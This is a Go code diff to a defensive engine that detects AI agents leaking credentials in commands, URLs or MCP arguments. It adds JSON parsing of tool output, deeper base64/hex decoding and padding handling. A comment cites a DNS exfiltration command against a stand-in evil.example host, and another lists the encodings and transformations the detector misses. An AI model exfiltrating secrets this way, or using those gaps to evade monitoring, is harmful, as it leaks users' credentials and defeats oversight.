@@ -6,8 +6,8 @@ import (
 	"encoding/base32"
 	"encoding/base64"
 	"encoding/hex"
+	"encoding/json"
 	"net/netip"
-	"net/url"
 	"regexp"
 	"sort"
 	"strings"
@@ -26,10 +26,27 @@ import (
 // when a tool result comes from a
 // credential-class source, the engine keeps keyed fingerprints of the
 // values in it; a later command, URL or MCP argument that carries one of
-// those values (raw, URL-encoded, base64 or hex) sets session.secret_flow.
+// those values in one of the forms listed below sets session.secret_flow.
 // Fingerprints are HMAC-SHA-256 under a random per-session salt, so the
 // exported session state neither contains the values nor lets anyone match
 // them across sessions or hosts.
+//
+// The match is a fingerprint match, so it finds a value only in the forms
+// the scan can produce from the outbound text: as written, with percent
+// escapes decoded, and under one or two layers of base64 (standard or
+// URL-safe alphabet, with or without padding) or hex, each layer holding
+// the value alone or text with the value in it (a line, the whole file);
+// in host labels also under base32. As written means as a whole word or a
+// whole piece between the punctuation the scan cuts at; a value that holds
+// '=' or ':' itself (base64 padding, "user:password") is looked for where
+// such a value travels (see params), and one that holds a space, a quote
+// or shell punctuation is found only encoded whole. It does not find a
+// value that was reversed, rotated, compressed, encrypted, changed in
+// case, split over several words or parameters, glued to other text, or
+// encoded in any other way or more than twice; and since the fingerprints
+// are taken from the output of the credential read as written, it does
+// not find a part of a value, or a value whose transformed form the
+// session produced with an earlier command and then pasted.
 //
 // Host names are a channel of their own (DNS exfiltration: curl
 // https://<hex>.evil.example/, dig, nslookup, ping). Every dotted name in
@@ -116,34 +133,75 @@ type secretValue struct {
 	weak    bool // kept for its entropy only (see secretFP.weak)
 }
 
+// Bounds of reading structured tool output (see structuredValues).
+const (
+	maxStructText   = 1 << 20 // bytes of an output handed to the JSON tokenizer
+	maxStructLeaves = 4096    // string values looked at
+	maxStructNest   = 2       // JSON found inside a string value: levels followed
+)
+
 // secretValues extracts credential values from the output of a
 // credential-class read: everything classify.FindSecrets recognises, plus
 // the values of KEY=VALUE / "key": "value" lines whose name is secret-like
 // or whose value looks machine generated (dotenv files, INI credential
 // files, JSON key files).
+//
+// The output is not always the file as text. A hook can hand over the
+// tool's result object as one line of JSON with the file in a string
+// member, and MCP tools reply with JSON documents that often carry their
+// text, itself JSON, inside a content block. In such an output the file's
+// lines are not lines and its quotes and newlines are escaped, so the text
+// rules above see nothing or the wrong span. Output that is JSON is
+// therefore also walked: every string value is read as text of its own,
+// and a string member under a secret-like name is that name's value, as
+// an indented "name": "value" line is.
 func secretValues(text string) []secretValue {
+	c := secretCollector{seen: map[string]int{}}
+	c.text(text)
+	c.structured(text, 0)
+	return c.out
+}
+
+// secretCollector gathers the values of one output, without duplicates.
+type secretCollector struct {
+	out    []secretValue
+	seen   map[string]int // value -> index in out
+	leaves int            // string values of structured output read so far
+}
+
+func (c *secretCollector) add(v, kind string, weak bool) {
+	v = strings.TrimSpace(v)
+	if len(v) < minSecretValue || len(v) > maxSecretValue {
+		return
+	}
+	if i, ok := c.seen[v]; ok {
+		if !weak {
+			c.out[i].weak = false
+		}
+		return
+	}
+	c.seen[v] = len(c.out)
+	c.out = append(c.out, secretValue{v, kind, weak})
+}
+
+// pair reads one name and its value.
+func (c *secretCollector) pair(name, v string) {
+	if strings.ContainsAny(v, " \t\r\n") {
+		return
+	}
+	if named := secretName(name); named || classify.Entropy(v) >= minValueEntropy {
+		c.add(v, "env_value", !named)
+	}
+}
+
+// text reads plain text: at most maxSecretText bytes of it, head and tail.
+func (c *secretCollector) text(text string) {
 	if len(text) > maxSecretText {
 		text = cutHead(text, maxSecretText/2) + "\n" + cutTail(text, maxSecretText/2)
 	}
-	var out []secretValue
-	seen := map[string]int{} // value -> index in out
-	add := func(v, kind string, weak bool) {
-		v = strings.TrimSpace(v)
-		if len(v) < minSecretValue || len(v) > maxSecretValue {
-			return
-		}
-		if i, ok := seen[v]; ok {
-			if !weak {
-				out[i].weak = false
-			}
-			return
-		}
-		seen[v] = len(out)
-		out = append(out, secretValue{v, kind, weak})
-	}
 	for _, h := range classify.FindSecrets(text) {
 		if h.Start >= 0 && h.End <= len(text) && h.Start < h.End {
-			add(text[h.Start:h.End], h.Kind, false)
+			c.add(text[h.Start:h.End], h.Kind, false)
 		}
 	}
 	lines := strings.SplitN(text, "\n", maxEnvLines+1)
@@ -156,15 +214,96 @@ func secretValues(text string) []secretValue {
 		if m == nil {
 			continue
 		}
-		v := strings.Trim(m[2], `"'`)
-		if strings.ContainsAny(v, " \t") {
-			continue
-		}
-		if named := secretName(m[1]); named || classify.Entropy(v) >= minValueEntropy {
-			add(v, "env_value", !named)
+		c.pair(m[1], strings.Trim(m[2], `"'`))
+	}
+}
+
+// structured walks text as JSON when it is JSON: one document or several
+// (JSON Lines). It reads tokens in document order, so a document that is
+// cut off or malformed is still read up to that point, the walk needs no
+// recursion however deep the document nests, and the same output always
+// yields the same values. Work is bounded: the tokenizer sees at most
+// maxStructText bytes, the walk stops after maxSecretText bytes of
+// document or maxStructLeaves string values, each value is read through
+// text (which caps it), and JSON inside a string is followed
+// maxStructNest levels.
+func (c *secretCollector) structured(text string, nest int) {
+	switch firstNonSpace(text) {
+	case '{', '[', '"':
+	default:
+		return
+	}
+	if len(text) > maxStructText {
+		text = text[:maxStructText]
+	}
+	dec := json.NewDecoder(strings.NewReader(text))
+	// frames holds, for each open object or array, the member name whose
+	// value comes next: "" inside an array, and before a name is read.
+	type frame struct {
+		object, wantName bool
+		name             string
+	}
+	var frames []frame
+	valueDone := func() {
+		if n := len(frames); n > 0 && frames[n-1].object {
+			frames[n-1].wantName, frames[n-1].name = true, ""
 		}
 	}
-	return out
+	for c.leaves < maxStructLeaves && dec.InputOffset() <= maxSecretText {
+		tok, err := dec.Token()
+		if err != nil {
+			return
+		}
+		switch t := tok.(type) {
+		case json.Delim:
+			switch t {
+			case '{':
+				frames = append(frames, frame{object: true, wantName: true})
+			case '[':
+				frames = append(frames, frame{})
+			default:
+				if len(frames) > 0 {
+					frames = frames[:len(frames)-1]
+				}
+				valueDone()
+			}
+		case string:
+			n := len(frames)
+			if n > 0 && frames[n-1].object && frames[n-1].wantName {
+				frames[n-1].wantName, frames[n-1].name = false, t
+				continue
+			}
+			c.leaves++
+			if len(t) >= minSecretValue {
+				// Only under a secret-like name: a result object also
+				// carries paths, ids and types of its own, which are
+				// not the file and would count as values on entropy.
+				if n > 0 && secretName(frames[n-1].name) {
+					c.pair(frames[n-1].name, t)
+				}
+				c.text(t)
+				if nest < maxStructNest {
+					c.structured(t, nest+1)
+				}
+			}
+			valueDone()
+		default:
+			valueDone()
+		}
+	}
+}
+
+// firstNonSpace returns the first byte of s that is not JSON white space,
+// or 0.
+func firstNonSpace(s string) byte {
+	for i := 0; i < len(s) && i < 4096; i++ {
+		switch s[i] {
+		case ' ', '\t', '\r', '\n':
+		default:
+			return s[i]
+		}
+	}
+	return 0
 }
 
 func (s *sessionState) fingerprint(v string) string {
@@ -341,14 +480,30 @@ func (s *sessionState) secretFlowHits(ev *event.Event, stop func() bool, collect
 	}
 	found := map[string]bool{}
 	fp := s.fingerprinter()
+	// matched are the candidates that were a remembered value, so that a
+	// second text carrying the same value (the value again in another
+	// encoding) is collected too: a candidate is fingerprinted once.
+	var matched map[string]string
 	if collect {
 		hits = map[string]string{}
+		matched = map[string]string{}
 		sc.collect = true
+		sc.again = func(c string) {
+			if kind, ok := matched[c]; ok {
+				if sc.root != "" {
+					c = sc.root
+				}
+				hits[c] = kind
+			}
+		}
 	}
-	sc.match = func(c string, weakToo bool) {
-		if x, ok := want[fp(c)]; ok && (weakToo || !x.weak) {
+	// look fingerprints a candidate as the value it would be (itself, or
+	// itself with base64 padding put back).
+	look := func(c, value string, weakToo bool) {
+		if x, ok := want[fp(value)]; ok && (weakToo || !x.weak) {
 			found[x.kind] = true
 			if hits != nil {
+				matched[c] = x.kind
 				if sc.root != "" {
 					c = sc.root
 				}
@@ -356,6 +511,8 @@ func (s *sessionState) secretFlowHits(ev *event.Event, stop func() bool, collect
 			}
 		}
 	}
+	sc.match = func(c string, weakToo bool) { look(c, c, weakToo) }
+	sc.bare = look
 	// Shortest first: a value hidden behind a long padding string is
 	// reached before the padding spends the byte budget.
 	sort.SliceStable(texts, func(i, j int) bool { return len(texts[i]) < len(texts[j]) })
@@ -424,12 +581,14 @@ const coarseSep = " \t\r\n'\"`;|&<>(){}[],"
 
 // Separator sets as byte tables (every separator is ASCII, so a byte scan
 // never splits a multi-byte rune): coarse words, words split at key/value
-// and URL punctuation, the same plus '/', and decoded text.
+// and URL punctuation, the same plus '/', decoded text, and a word split
+// into the parameters of a query string or form body.
 var (
 	sepCoarse  = sepTable(coarseSep)
 	sepKV      = sepTable("=:&?@#")
 	sepKVPath  = sepTable("=:&?@#/")
 	sepDecoded = sepTable(coarseSep + "=:")
+	sepParam   = sepTable("?&#")
 )
 
 func sepTable(seps string) *[256]bool {
@@ -466,11 +625,15 @@ func fields(s string, sep *[256]bool, f func(string)) {
 // the work budget instead: every loop step and every candidate looked up
 // is charged to it (see step), useless ones included.
 type flowScan struct {
-	budget    int
-	seen      map[string]uint8              // candidate -> what was done with it (seen* bits)
-	lens      [maxSecretValue/64 + 1]uint64 // bit n: a remembered value is n bytes long
-	anyLen    bool
-	match     func(c string, weakToo bool)
+	budget int
+	seen   map[string]uint8              // candidate -> what was done with it (seen* bits)
+	lens   [maxSecretValue/64 + 1]uint64 // bit n: a remembered value is n bytes long
+	anyLen bool
+	match  func(c string, weakToo bool)
+	// bare, when set, is called with a candidate that could be a
+	// remembered value written without its base64 padding, and with the
+	// padding put back (see consider).
+	bare      func(c, padded string, weakToo bool)
 	exhausted bool
 	// work counts the steps charged so far; stop, when set, is polled
 	// every flowClockEvery steps (at clockAt) and ends the scan.
@@ -485,9 +648,16 @@ type flowScan struct {
 	ok64   []bool
 	buf    []byte
 	// With collect, root is the text a candidate under consideration was
-	// derived from (a token being decoded, a dotted name being split).
+	// derived from (a token being decoded, a dotted name being split), and
+	// again is told of every candidate met a second time: one that
+	// matched is carried by this root too.
 	collect bool
 	root    string
+	again   func(c string)
+	// texts are the decoded texts gone through so far, each with the mode
+	// its words were considered in: a base64 word and the same word
+	// without its padding decode to one text.
+	texts map[string]candMode
 }
 
 // step charges n units of work. It reports false, and marks the scan
@@ -518,12 +688,29 @@ func (sc *flowScan) isLen(n int) bool {
 
 func (sc *flowScan) setLen(n int) { sc.lens[n>>6] |= 1 << (n & 63) }
 
+// padLen reports whether a candidate of n bytes could be a remembered
+// value without its base64 padding: one or two bytes short of a
+// remembered length that is a multiple of four.
+func (sc *flowScan) padLen(n int) bool {
+	if sc.bare == nil {
+		return false
+	}
+	switch n & 3 {
+	case 3:
+		return sc.isLen(n + 1)
+	case 2:
+		return sc.isLen(n + 2)
+	}
+	return false
+}
+
 // What consider did with a candidate.
 const (
 	seenAll     uint8 = 1 << iota // fingerprinted against every remembered value
 	seenStrong                    // fingerprinted against values that are credentials by format or name
 	seenDecoded                   // base64 and hex decodings tried
 	seenBase32                    // base32 decoding tried (labels only)
+	seenDeep                      // what the decodings yielded was itself decoded
 )
 
 // candMode says where a candidate came from, which decides which
@@ -531,51 +718,228 @@ const (
 type candMode uint8
 
 const (
-	candToken   candMode = iota // a token of the outbound text: any value; decoded
-	candDecoded                 // text a decoding produced: any value; not decoded again
-	candLabel                   // a DNS label or consecutive labels run together: strong values raw; decoded, base32 too
-	candDotted                  // consecutive labels with their dots: strong values raw; not decoded
+	candToken    candMode = iota // a token of the outbound text: any value; decoded, twice
+	candDecoded                  // text a decoding produced: any value; decoded once more
+	candDecoded2                 // text the second decoding produced: any value; not decoded again
+	candLabel                    // a DNS label or consecutive labels run together: strong values raw; decoded, base32 too
+	candDotted                   // consecutive labels with their dots: strong values raw; not decoded
+	candParam                    // a parameter value or URL userinfo with key/value punctuation in it: strong values raw; not decoded
 )
 
 // flowCandidates considers every substring of text that could be a whole
-// credential value: tokens at three granularities, each also after URL,
-// base64 and hex decoding (one level). Tokens with a dot are remembered
-// for the label pass.
+// credential value: the words of the text, each cut at three granularities
+// (see word), each also with its percent escapes decoded and after base64
+// and hex decoding (two levels). Tokens with a dot are remembered for the
+// label pass.
 func flowCandidates(text string, sc *flowScan) {
-	versions := []string{text}
-	if strings.ContainsRune(text, '%') {
-		if d, err := url.QueryUnescape(text); err == nil && d != text {
-			versions = append(versions, d)
-		}
+	// Splitting at three granularities reads each byte several times.
+	if !sc.step(len(text) >> 2) {
+		return
 	}
-	for _, v := range versions {
-		// Splitting at three granularities reads each byte several times.
-		if !sc.step(len(v) >> 2) {
-			return
-		}
-		fields(v, sepCoarse, func(tok string) {
-			if sc.exhausted {
-				return
-			}
-			sc.consider(tok, candToken)
-			sc.noteName(tok)
-			fields(tok, sepKV, func(sub string) {
-				if sub != tok {
-					sc.consider(sub, candToken)
-					sc.noteName(sub)
-				}
-			})
-			fields(tok, sepKVPath, func(sub string) {
-				if sub != tok {
-					sc.consider(sub, candToken)
-					sc.noteName(sub)
-				}
-			})
-		})
+	form := hasEscape(text)
+	fields(text, sepCoarse, func(tok string) {
 		if sc.exhausted {
 			return
 		}
+		sc.word(tok, candToken)
+		sc.unescaped(tok, form)
+	})
+}
+
+// word considers one word of outbound or decoded text: the word, its
+// pieces between key/value and URL punctuation, the same also cut at '/',
+// and the values those cuts take apart (see params). Pieces of outbound
+// text that could be host names are remembered for the label pass. It
+// reports whether the word held key/value or URL punctuation.
+func (sc *flowScan) word(tok string, mode candMode) (cut bool) {
+	names := mode == candToken
+	sc.consider(tok, mode)
+	if names {
+		sc.noteName(tok)
 	}
+	piece := func(sub string) {
+		if sub != tok {
+			cut = true
+			sc.consider(sub, mode)
+			if names {
+				sc.noteName(sub)
+			}
+		}
+	}
+	fields(tok, sepKV, piece)
+	// Without a '/' the second cut would repeat the first.
+	if strings.IndexByte(tok, '/') >= 0 {
+		kv := cut
+		fields(tok, sepKVPath, piece)
+		cut = kv
+	}
+	if cut {
+		sc.params(tok)
+	}
+	return cut
+}
+
+// params considers the values the key/value cuts of word take apart
+// because they hold '=', ':' or '@' themselves: base64 padding after the
+// '=' of a pair, "user:password", "sig=<signature>". It looks where such a
+// value travels: of each parameter of a query string or form body (the
+// pieces between '?', '&' and '#') the parameter itself and what follows
+// each of its '=' (the first in "t=<value>", the second in
+// "--post-data=t=<value>"), and the userinfo of a URL.
+func (sc *flowScan) params(tok string) {
+	if strings.IndexByte(tok, '=') >= 0 {
+		fields(tok, sepParam, func(p string) {
+			if p != tok {
+				sc.consider(p, candParam)
+			}
+			for rest := p; ; {
+				i := strings.IndexByte(rest, '=')
+				if i < 0 {
+					break
+				}
+				rest = rest[i+1:]
+				sc.consider(rest, candParam)
+			}
+		})
+	}
+	if strings.IndexByte(tok, '@') > 0 {
+		auth := tok
+		if i := strings.Index(auth, "://"); i >= 0 {
+			auth = auth[i+3:]
+		}
+		if i := strings.IndexAny(auth, "/?#"); i >= 0 {
+			auth = auth[:i]
+		}
+		if i := strings.LastIndexByte(auth, '@'); i > 0 {
+			sc.consider(auth[:i], candParam)
+		}
+	}
+}
+
+// settingShaped reports whether a parameter value reads as a setting
+// rather than a credential. Values with ':' or '=' in them are mostly
+// settings, also under secret-like names (OAUTH_TOKEN_URL, SESSION_REDIS,
+// KMS_KEY_ID, TOKEN_EXPIRES_AT), and they are passed along in ordinary
+// requests: a URL of any scheme, a host with or without a port, an
+// identifier or timestamp punctuated by several colons (an ARN, a URN, a
+// MAC address; "user:password" has one), and text without the mix of
+// characters a generated secret has.
+func settingShaped(s string) bool {
+	return strings.Count(s, ":") > 1 || strings.Contains(s, "://") || hostShaped(s) ||
+		classify.Entropy(s) < minValueEntropy
+}
+
+// unescaped considers a word again as the server reads it: with its percent
+// escapes decoded, and also with '+' read as a space, as in a form body.
+// It works word by word and leaves a '%' that starts no escape as it is,
+// so one stray percent sign on a command line (a --write-out format, a
+// date format) does not hide an encoded value elsewhere on it, and text
+// without escapes is not scanned twice. form says that the text holds a
+// percent escape somewhere: only then is '+' read as a space, because in
+// text that is not encoded at all a '+' is part of base64 or of an option
+// far more often than it stands for a space, and a long base64 word would
+// be taken apart and decoded a second time for nothing.
+func (sc *flowScan) unescaped(tok string, form bool) {
+	pct := strings.IndexByte(tok, '%') >= 0
+	plus := form && strings.IndexByte(tok, '+') >= 0
+	if !pct && !plus {
+		return
+	}
+	if sc.collect && sc.root == "" {
+		// The escaped word is what the text holds, not the decoded value.
+		sc.root = tok
+		defer func() { sc.root = "" }()
+	}
+	for _, space := range [2]bool{false, true} {
+		if space && !plus || !space && !pct {
+			continue
+		}
+		d, changed := unescape(tok, space)
+		if !changed || !sc.step(1+len(d)>>2) {
+			continue
+		}
+		fields(d, sepCoarse, func(w string) {
+			if sc.step(1) {
+				sc.word(w, candToken)
+			}
+		})
+	}
+}
+
+// hasEscape reports whether s holds a percent escape: '%' and two hex
+// digits.
+func hasEscape(s string) bool {
+	for i := 0; i+2 < len(s); i++ {
+		j := strings.IndexByte(s[i:], '%')
+		if j < 0 {
+			return false
+		}
+		i += j
+		if i+2 < len(s) && unhex(s[i+1]) >= 0 && unhex(s[i+2]) >= 0 {
+			return true
+		}
+	}
+	return false
+}
+
+// unescape decodes the percent escapes of s and, with plus, reads '+' as a
+// space, as url.QueryUnescape does; unlike it, a '%' that starts no escape
+// stays as it is. It reports whether anything was decoded.
+func unescape(s string, plus bool) (string, bool) {
+	escape := func(i int) (byte, bool) {
+		if i+2 >= len(s) {
+			return 0, false
+		}
+		hi, lo := unhex(s[i+1]), unhex(s[i+2])
+		return byte(hi<<4 | lo), hi >= 0 && lo >= 0
+	}
+	first := -1
+	for i := 0; i < len(s) && first < 0; i++ {
+		switch s[i] {
+		case '+':
+			if plus {
+				first = i
+			}
+		case '%':
+			if _, ok := escape(i); ok {
+				first = i
+			}
+		}
+	}
+	if first < 0 {
+		return s, false
+	}
+	b := make([]byte, first, len(s))
+	copy(b, s)
+	for i := first; i < len(s); i++ {
+		c := s[i]
+		switch c {
+		case '+':
+			if plus {
+				c = ' '
+			}
+		case '%':
+			if v, ok := escape(i); ok {
+				c = v
+				i += 2
+			}
+		}
+		b = append(b, c)
+	}
+	return string(b), true
+}
+
+// unhex returns the value of a hex digit, or -1.
+func unhex(c byte) int {
+	switch {
+	case c >= '0' && c <= '9':
+		return int(c - '0')
+	case c >= 'a' && c <= 'f':
+		return int(c-'a') + 10
+	case c >= 'A' && c <= 'F':
+		return int(c-'A') + 10
+	}
+	return -1
 }
 
 // maxFoldName is the longest token that is put through IDNA-style folding
@@ -646,18 +1010,26 @@ func (sc *flowScan) want(n int, mode candMode) uint8 {
 		return 0
 	}
 	var w uint8
-	if sc.isLen(n) {
+	if sc.isLen(n) || sc.padLen(n) {
 		switch {
-		case mode == candToken || mode == candDecoded:
+		case mode == candToken || mode == candDecoded || mode == candDecoded2:
 			w = seenAll | seenStrong
 		case n >= minLabelValue:
 			// Raw in a host name: a short value ("staging-api") is as
-			// likely an ordinary label as a leak.
+			// likely an ordinary label as a leak. A parameter value
+			// with key/value punctuation in it: a short one, or one kept
+			// only for its entropy, is as likely a setting ("read:user",
+			// an option string, an image reference).
 			w = seenStrong
 		}
 	}
-	if (mode == candToken || mode == candLabel) && n >= 12 {
-		w |= seenDecoded // decodings need 12+ bytes
+	if n >= 12 { // decodings need 12+ bytes
+		switch mode {
+		case candToken, candLabel:
+			w |= seenDecoded | seenDeep
+		case candDecoded:
+			w |= seenDecoded
+		}
 	}
 	if mode == candLabel && n >= 13 {
 		w |= seenBase32
@@ -685,7 +1057,13 @@ func (sc *flowScan) consider(c string, mode candMode) {
 		// ends in a top-level domain.
 		return
 	}
+	if mode == candParam && settingShaped(c) {
+		return
+	}
 	have, ok := sc.seen[c]
+	if ok && sc.again != nil {
+		sc.again(c)
+	}
 	todo := want &^ have
 	if todo == 0 {
 		return // done already
@@ -702,21 +1080,70 @@ func (sc *flowScan) consider(c string, mode candMode) {
 	}
 	sc.seen[c] = have | todo
 	if todo&(seenAll|seenStrong) != 0 {
-		if !sc.step(costFingerprint + len(c)>>2) {
-			return
+		if sc.isLen(len(c)) {
+			if !sc.step(costFingerprint + len(c)>>2) {
+				return
+			}
+			sc.match(c, todo&seenAll != 0)
 		}
-		sc.match(c, todo&seenAll != 0)
+		// A value that ends in base64 padding travels without it: '='
+		// is a separator of this scan, so after "k=", in a path segment
+		// or in a header written without a space the value is cut there;
+		// a host label cannot carry padding at all; and encoders that
+		// drop padding send the same secret without it. So a candidate
+		// in the base64 alphabet that is one or two bytes short of a
+		// remembered length is also tried with the padding put back.
+		if sc.padLen(len(c)) && isBase64ish(c) && strings.IndexByte(c, '=') < 0 {
+			if !sc.step(costFingerprint + len(c)>>2) {
+				return
+			}
+			sc.bare(c, c+"=="[:4-(len(c)&3)], todo&seenAll != 0)
+		}
 	}
-	if todo&(seenDecoded|seenBase32) == 0 || !sc.step(costDecode+len(c)>>2) {
+	if todo&(seenDecoded|seenDeep|seenBase32) == 0 || !sc.step(costDecode+len(c)>>2) {
 		return
 	}
 	if sc.collect && sc.root == "" {
 		sc.root = c
 		defer func() { sc.root = "" }()
 	}
-	for _, d := range decodings(c, todo&seenDecoded != 0, todo&seenBase32 != 0) {
-		sc.consider(strings.TrimSpace(d), candDecoded)
-		fields(d, sepDecoded, func(tok string) { sc.consider(tok, candDecoded) })
+	// What a token or label decodes to is decoded once more (a value in
+	// base64 inside a base64 body, hex of base64); the recursion ends
+	// there, at candDecoded2.
+	next := candDecoded2
+	if mode == candToken || mode == candLabel {
+		next = candDecoded
+	}
+	for _, d := range decodings(c, todo&(seenDecoded|seenDeep) != 0, todo&seenBase32 != 0) {
+		if !sc.step(len(d) >> 2) {
+			return
+		}
+		if !sc.collect {
+			// The same text again, its words considered in a mode that
+			// did at least as much: nothing is left to find in it. (With
+			// collect it is gone through again, for the text it came
+			// from this time.)
+			if m, ok := sc.texts[d]; ok && m <= next {
+				continue
+			}
+			if sc.texts == nil {
+				sc.texts = map[string]candMode{}
+			}
+			sc.texts[d] = next
+		}
+		sc.consider(strings.TrimSpace(d), next)
+		fields(d, sepCoarse, func(tok string) {
+			// As a word of outbound text is: a decoded request body or
+			// file holds its values behind the same punctuation.
+			if !sc.word(tok, next) {
+				return
+			}
+			// And cut at '=' and ':' alone, for a value that holds other
+			// URL punctuation; without any, word made these pieces.
+			if strings.IndexByte(tok, '?') >= 0 || strings.IndexByte(tok, '@') >= 0 || strings.IndexByte(tok, '#') >= 0 {
+				fields(tok, sepDecoded, func(sub string) { sc.consider(sub, next) })
+			}
+		})
 	}
 }
 
